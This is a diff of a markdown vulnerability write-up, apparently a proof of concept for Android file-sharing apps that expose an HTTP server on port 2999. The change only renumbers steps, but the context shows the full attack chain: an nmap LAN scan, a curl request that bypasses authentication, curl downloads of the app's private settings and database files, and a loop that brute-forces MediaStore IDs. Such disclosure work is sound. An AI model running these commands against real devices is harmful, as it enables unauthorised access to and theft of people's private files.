@@ -20,14 +20,14 @@ Some Android file-sharing apps run local HTTP server (port 2999) for peer-to-pee
 nmap -p 2999 --open 192.168.x.x/24
 ```
 
-2. Auth bypass:
+1. Auth bypass:
 
 ```bash
 curl http://192.168.x.x:2999/DontExist
 # Returns HTTP 200, empty body — attacker's IP now trusted
 ```
 
-3. Download arbitrary files:
+1. Download arbitrary files:
 
 ```bash
 curl "http://192.168.x.x:2999/download?metadatatype=file&metadataid=%2Fdata%2Fdata%2F<app.package.name>%2Fshared_prefs%2FSettings.xml&filetype=raw"
@@ -35,7 +35,7 @@ curl "http://192.168.x.x:2999/download?metadatatype=file&metadataid=%2Fdata%2Fda
 curl "http://192.168.x.x:2999/download?metadatatype=file&metadataid=%2Fdata%2Fdata%2F<app.package.name>%2Fdatabases%2Fmediastore.db&filetype=raw"
 ```
 
-4. Brute-force MediaStore IDs:
+1. Brute-force MediaStore IDs:
 
 ```bash
 for id in $(seq 1 5000); do
@@ -43,7 +43,7 @@ for id in $(seq 1 5000); do
 done
 ```
 
-5. Parse `mediastore.db` (SQLite) for full filesystem paths, then download each.
+1. Parse `mediastore.db` (SQLite) for full filesystem paths, then download each.
 
 ## HTTP Examples
 
